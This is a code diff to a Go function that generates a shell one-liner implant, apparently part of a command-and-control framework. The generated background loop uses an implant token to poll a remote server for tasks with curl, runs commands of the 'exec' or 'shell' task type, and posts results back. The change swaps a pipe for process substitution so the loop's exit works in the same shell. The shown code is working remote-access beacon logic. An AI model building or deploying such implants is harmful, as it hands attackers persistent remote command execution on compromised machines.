@@ -137,7 +137,7 @@ func GenerateOneliner(in OnelinerInput) (string, error) {
 			`case "$SL" in *[!0-9]*|"")SL=5;; esac;[ "$SL" -lt 5 ]&&SL=5;[ "$SL" -gt 300 ]&&SL=300;`+
 			`[ -n "$SID" ]||{ sleep 10;continue; };`+
 			`T=$(curl -fsS -m 15 -H "$H" -H "X-Session-Token: $ST" -H "Accept: application/json" "$URL/tasks?session_id=$SID" 2>/dev/null)||{ sleep 5;continue; };`+
-			`printf "%%s\n" "$T"|while IFS="|" read -r TID TT TP TC;do `+
+			`while IFS="|" read -r TID TT TP TC;do `+
 			`[ -n "$TID" ]||continue;`+
 			`case "$TT" in `+
 			`exec|shell)`+
@@ -154,7 +154,7 @@ func GenerateOneliner(in OnelinerInput) (string, error) {
 			`-d "{\"task_id\":\"$TID\",\"success\":true,\"output\":\"bye\",\"started_at\":0,\"ended_at\":0}" >/dev/null 2>&1;`+
 			`exit 0;;`+
 			`esac;`+
-			`done;`+
+			`done < <(printf "%%s\n" "$T");`+
 			`sleep "$SL";`+
 			`done' &`,
 			in.ImplantToken, strings.TrimRight(base, "/")), nil
